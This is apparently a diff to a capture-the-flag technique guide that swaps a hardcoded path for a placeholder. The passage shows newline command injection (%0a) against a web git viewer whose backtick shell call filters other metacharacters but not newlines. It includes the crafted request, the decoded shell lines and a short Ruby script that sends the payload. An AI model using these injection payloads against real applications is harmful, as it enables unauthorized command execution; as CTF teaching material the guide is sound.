@@ -239,13 +239,13 @@ montage valid_upc.png inject.png -tile 2x1 -geometry +0+0 payload.png
 **Pattern (gitfab):** A web-based repository viewer shells out to git CLI using backticks: `` `git show "#{path}"` ``. The application sanitizes shell metacharacters (`<`, `>`, `|`, `;`, `&`) but allows newlines. URL-encoded newline (`%0a`) in the path parameter breaks out of the git command and injects arbitrary shell commands.
 
 ```text
-GET /file/test%22%0acat%20/home/ctf/flag.txt%0aecho%20%22 HTTP/1.1
+GET /file/test%22%0acat%20<WORKDIR>/flag.txt%0aecho%20%22 HTTP/1.1
 ```
 
 Decoded, this becomes:
 ```bash
 git show "test"
-cat /home/ctf/flag.txt
+cat <WORKDIR>/flag.txt
 echo ""
 ```
 
@@ -253,7 +253,7 @@ echo ""
 require 'httparty'
 
 # URL-encode newline injection
-path = 'test"%0acat /home/ctf/flag.txt%0aecho "'
+path = 'test"%0acat <WORKDIR>/flag.txt%0aecho "'
 response = HTTParty.get("http://target/file/#{URI.encode_www_form_component(path)}")
 puts response.body
 ```
